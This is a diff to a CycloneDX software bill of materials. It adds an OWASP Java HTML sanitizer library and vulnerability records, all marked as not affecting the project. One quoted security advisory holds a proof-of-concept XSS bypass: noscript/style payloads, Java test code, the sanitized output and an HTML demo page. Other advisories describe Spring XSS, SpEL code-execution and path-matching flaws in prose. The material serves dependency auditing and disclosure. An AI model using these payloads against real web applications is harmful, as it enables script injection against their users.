@@ -1,10 +1,10 @@
 {
   "bomFormat": "CycloneDX",
   "specVersion": "1.5",
-  "serialNumber": "urn:uuid:5c75f03d-6942-4020-bd0c-ad828b6f4bc7",
+  "serialNumber": "urn:uuid:1487b6d5-a124-4f1c-9111-6634a21e0740",
   "version": 1,
   "metadata": {
-    "timestamp": "2026-12-03T16:57:08Z",
+    "timestamp": "2026-12-04T08:52:55Z",
     "tools": {
       "components": [
         {
@@ -1613,6 +1613,75 @@
     },
     {
       "type": "library",
+      "bom-ref": "6f7400f6-6b9f-42b0-b893-4753ebb1922f",
+      "group": "com.googlecode.owasp-java-html-sanitizer",
+      "name": "owasp-java-html-sanitizer",
+      "version": "20220608.1",
+      "description": "Takes third-party HTML and produces HTML that is safe to embed in your web application. Fast and easy to configure.",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "2313db129cd6f2a0b0ab8a89a582cef0"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "35113149eac392d2bdb1529ddcd5e1e94bdc235a"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "8b90845e05f7d6bbed8cfaa0cc2a239a053a7375e62b1052f4e9060ad42bc168"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "2c50fa3f69d8b014f541637a53bdef86d175cfd544880fc4c5fce598a9a5091a6268f382f1fb30d37858c02855340252"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "b2419a4007c2cdeb2ca7af93e73e09e31ab2855ecb780f29f32026f278471e6f9a5086f2945b46d875c48daf0cc43e2e7c20f9ca73db01865d3132becafb8617"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "cbe7de6b754a7a9afde7c0bc763ac08257912795e037f8b3dc4277c28054f05d"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "0e3923a26217b9ee2817585dd7e51c70c5ca73d5bed845f3d10604cd91ecdc9ed4343493dd320ea0dbb260e55e72756a16cb8a34f61c2472e706b2c775d74fa9"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "c14a28a869012a396556b67c9636be858f5d5fbfa021826166e16cb7909ddd5f8e92dd713da281c9a8b1fa8e6e183db0"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0"
+          }
+        }
+      ],
+      "purl": "pkg:maven/com.googlecode.owasp-java-html-sanitizer/owasp-java-html-sanitizer@20220608.1?type=jar",
+      "externalReferences": [
+        {
+          "type": "website",
+          "url": "https://github.com/OWASP/java-html-sanitizer/owasp-java-html-sanitizer"
+        },
+        {
+          "type": "issue-tracker",
+          "url": "https://github.com/OWASP/java-html-sanitizer/issues"
+        },
+        {
+          "type": "mailing-list",
+          "url": "https://groups.google.com/forum/#!forum/owasp-java-html-sanitizer-support"
+        },
+        {
+          "type": "vcs",
+          "url": "https://github.com/OWASP/java-html-sanitizer/owasp-java-html-sanitizer"
+        }
+      ]
+    },
+    {
+      "type": "library",
       "bom-ref": "e025421d-6dea-4def-a344-070916e6d7c9",
       "group": "org.springframework",
       "name": "spring-beans",
@@ -2752,6 +2821,12 @@
     {
       "ref": "b49aaea5-cf03-4cf7-8c2d-0c344786d988",
       "dependsOn": []
+    },
+    {
+      "ref": "6f7400f6-6b9f-42b0-b893-4753ebb1922f",
+      "dependsOn": [
+        "9b6df1c3-ab2d-477c-a29d-38c0452044fe"
+      ]
     },
     {
       "ref": "e025421d-6dea-4def-a344-070916e6d7c9",
@@ -4101,6 +4176,41 @@
       ]
     },
     {
+      "id": "GHSA-549f-4rpc-3rw9",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 6.1,
+          "severity": "medium",
+          "method": "CVSSv31",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+        }
+      ],
+      "cwes": [
+        79
+      ],
+      "description": "Spring MVC and WebFlux applications that obtain a data-binding Errors instance with HTML escaping enabled and then render field errors using the no-argument Errors.getFieldErrors() or Errors.getFieldError() accessors are vulnerable to arbitrary HTML/JavaScript code injection, potentially resulting in a reflected cross-site scripting (XSS) vulnerability.\n* Spring Framework 7.0.0 - 7.0.8\n* Spring Framework 6.2.0 - 6.2.19\n* Spring Framework 6.1.0 - 6.1.28\n* Spring Framework 6.0.0 - 6.0.30\n* Spring Framework 5.3.0 - 5.3.49\n* Spring Framework 5.2.25.RELEASE and earlier\n\n### Fixed Versions\n\nThe following versions contain fixes for CVE-2026-59281:\n\n| Spring Framework Version | Fixed Version | Availability |\n|---|---|---|\n| 7.0.0 – 7.0.8 | 7.0.9 | Open Source |\n| 6.2.0 – 6.2.19 | 6.2.20 | Enterprise Support Only |\n| 6.1.0 – 6.1.28 | 6.1.29 | Enterprise Support Only |\n| 6.0.0 – 6.0.30 | 6.0.31 | Enterprise Support Only |\n| 5.3.0 – 5.3.49 | 5.3.50 | Enterprise Support Only |\n| 5.2.25.RELEASE and earlier | 5.2.26 | Enterprise Support Only",
+      "published": "2026-08-27T21:31:39Z",
+      "updated": "2026-12-03T21:36:08Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
+      },
+      "affects": [
+        {
+          "ref": "bfc246be-49b2-4f74-bb13-ad731924d7af"
+        }
+      ]
+    },
+    {
       "id": "CVE-2026-41706",
       "source": {
         "name": "NVD",
@@ -4298,7 +4408,7 @@
       ],
       "description": "ELRequestMatcher evaluates a provided SpEL expression against an unrestricted evaluation context that grants full reflection, type references, and arbitrary method invocation, rather than a context limited to its documented request-matching operations.\n\n\n\n Because Spring Framework's data binding auto-discovers a property editor for this type by naming convention, an application that binds untrusted input to a bean property of this matcher type can have that input evaluated as a SpEL expression under this permissive context, if invoked by the application.\n\n\n\n This can allow an attacker who controls such bound input to achieve remote code execution in the application's process.",
       "published": "2026-12-02T07:17:17Z",
-      "updated": "2026-12-02T19:26:40Z",
+      "updated": "2026-12-03T05:19:12Z",
       "analysis": {
         "state": "not_affected",
         "justification": "code_not_present",
@@ -4482,6 +4592,40 @@
       "affects": [
         {
           "ref": "f6e5a4d2-fb65-41db-9fee-046473ad0ee4"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-g9gq-3pfx-2gw2",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 8.6,
+          "severity": "high",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N"
+        }
+      ],
+      "cwes": [
+        79
+      ],
+      "description": "### Summary\nIt is observed that OWASP java html sanitizer is vulnerable to XSS if HtmlPolicyBuilder allows `noscript` and `style` tags with `allowTextIn` inside the style tag. This could lead to XSS if the payload is crafted in such a way that it does not sanitise the CSS and allows tags which is not mentioned in HTML policy. \n\n### Details\n\nThe OWASP java HTML sanitizer is vulnerable to XSS. This only happens when HtmlPolicyBuilder allows `noscript` & `style` tag with `allowTextIn` inside style tags.\n\nThe following condition is very edge case but if users combine a HtmlPolicyBuilder with any other tags except `noscript` and allow `style` tag with `allowTextIn` inside the style tag then In this case sanitizer would be safe from XSS. This happens because how the browser also perceives `noscript` tags post sanitization. \n\n### PoC\n\n1.  Lets create a `HtmlPolicyBuilder` which allows `p, noscript, style` html tags and allows `.allowTextIn(\"style\")`.\n2.  There are two XSS payloads which very identical and only difference is one has p tag and other has noscript tag.\nThese payload have script tags that could be vulnerable to XSS and should be stripped out after sanitisation.\n\n```HTML\n1. <noscript><style></noscript><script>alert(1)</script>\n2. <p><style></p><script>alert(1)</script>\n```\n\n3. Run the following piece of code which sanitizes the payload. \n\n```java\npublic class main {\n\tprivate static final String ALLOWED_HTML_TAGS = \"p, noscript, style\";\n\n\t/**\n\t * Description of vulnerability :\n\t *  The OWASP Sanitizer sanitize the user inputs w.r.t to defined whitelisted HTML tags.\n\t *  However, if script tags is not allowed in the HTML element policy yet it can lead to XSS in edge cases.\n\t */\n\n\tpublic static void main(String[] args) {\n\t\twithAllowedTextAndStyleTag();\n\t}\n\n\t/**\n\t *  Test case : Vulnerable to XSS\n\t */\n\tpublic static void withAllowedTextAndStyleTag() {\n\t\tHtmlPolicyBuilder htmlPolicyBuilder = new HtmlPolicyBuilder();\n\t\tPolicyFactory policy = htmlPolicyBuilder\n\t\t\t\t.allowElements(ALLOWED_HTML_TAGS.split(\"\\\\s*,\\\\s*\"))\n\t\t\t\t.allowTextIn(\"style\")\n\t\t\t\t.toFactory();\n\t\tString untrustedHTMLOne = \"<noscript><style></noscript><script>alert(1)</script>\";\n\t\tString untrustedHTMLTwo = \"<p><style></p><script>alert(1)</script>\";\n\n\t\tSystem.out.println(\"PAYLOAD: \" + untrustedHTMLOne +\"\\nSANITIZED OUTPUT: \" + policy.sanitize(untrustedHTMLOne));\n\t\tSystem.out.println(\"PAYLOAD: \" + untrustedHTMLTwo +\"\\nSANITIZED OUTPUT: \" + policy.sanitize(untrustedHTMLTwo));\n\t}\n}\n```\n\nUse the latest library version \n\n```xml\n\t\t<dependency>\n\t\t\t<groupId>com.googlecode.owasp-java-html-sanitizer</groupId>\n\t\t\t<artifactId>owasp-java-html-sanitizer</artifactId>\n\t\t\t<version>20240325.1</version>\n\t\t</dependency>\n```\n\n4. Output of the POC code should look like this \n\n```HTML\n\nPAYLOAD: <noscript><style></noscript><script>alert(1)</script>\nSANITIZED OUTPUT: <noscript><style></noscript><script>alert(1)</script></style></noscript>\n\n\nPAYLOAD: <p><style></p><script>alert(1)</script>\nSANITIZED OUTPUT: <p><style></p><script>alert(1)</script></style></p>\n\n```\n\n5. Lets understand what happened in sanitization process below \n\n```txt\n--------------------------| --> anything after style tag is cosidered as CSS and not sanitized \nPAYLOAD: <noscript><style> {</noscript><script>alert(1)</script>} -> CSS\n\n-----------------------------------| --> after sanitization, payload in script tag remained same and style and noscript tags is closed. \nSANITIZED OUTPUT: <noscript><style>{</noscript><script>alert(1)</script>}</style></noscript>\n\n-------------------| --> anything after style tag is cosidered as CSS and not sanitized \nPAYLOAD: <p><style></p>{<script>alert(1)</script>} -> CSS\n\n--------------------------- | --> after sanitization payload in script tag remained same and style and p tags is closed. \nSANITIZED OUTPUT: <p><style>{</p><script>alert(1)</script>}</style></p>\n\n```\n\n6. Lets create a sample html page and copy both sanitized output which should be generated in step 5 \n\n```HTML\n\n<!DOCTYPE html>\n<html lang=\"en\">\n<head>\n    <meta charset=\"UTF-8\">\n    <title>POC OF SANITIZER OUTPUT</title>\n</head>\n<body>\n\n<!--XSS OUTPUT : <noscript><style></noscript><script>alert(1)</script></style></noscript>-->\n<noscript><style></noscript><script>alert(1)</script></style></noscript>\n\n<!-- SAFE OUTPUT -->\n<p><style></p><script>alert(1)</script></style></p>\n\n</body>\n</html>\n```\n\n\n\n7. Open this HTML page in the browser it should pop an alert.\n\n![Alt text](https://github.com/user-attachments/assets/0b96a6c2-818e-4a21-80df-42c4cf26bafd \"Leads to XSS\")\n\n8. Open inspect element to understand what happened. If users look closely a payload combined with p tag and style tag did not cause XSS and browser percived anything after style tag as CSS. \n\n![SAFE from XSS](https://github.com/user-attachments/assets/b6c657fc-32df-4006-9ee8-ca6598f094ad \"Safe from XSS\")\n\n9. The payload which combined with noscript tag and style tag did caused XSS.\nThe broswer perceived noscript and which wrapped `style` tag then closed noscript tag and after that script payload is considered as valid HTML tag and it executed in browser and this leads to XSS because this is very different then what happened in the last example with p tag.\n\n![XSS POC](https://github.com/user-attachments/assets/abfe0112-c63e-4149-a343-509b25db1b60 \"Leads to XSS\")\n\n\n### Impact\n1. This potentially could leads to XSS in applications. \nRef : https://owasp.org/www-community/attacks/xss/",
+      "published": "2025-11-25T22:10:17Z",
+      "updated": "2026-12-03T15:46:55Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
+      },
+      "affects": [
+        {
+          "ref": "6f7400f6-6b9f-42b0-b893-4753ebb1922f"
         }
       ]
     },
@@ -6841,7 +6985,7 @@
       ],
       "description": "Request matchers created by EndpointRequest and PathRequest may not correctly handle paths with trailing slashes.\nThis may prevent security matching rules from having the intended effect and leave a path unintentionally unsecured.",
       "published": "2026-12-02T08:17:45Z",
-      "updated": "2026-12-02T19:26:40Z",
+      "updated": "2026-12-03T05:19:12Z",
       "analysis": {
         "state": "not_affected",
         "justification": "code_not_present",
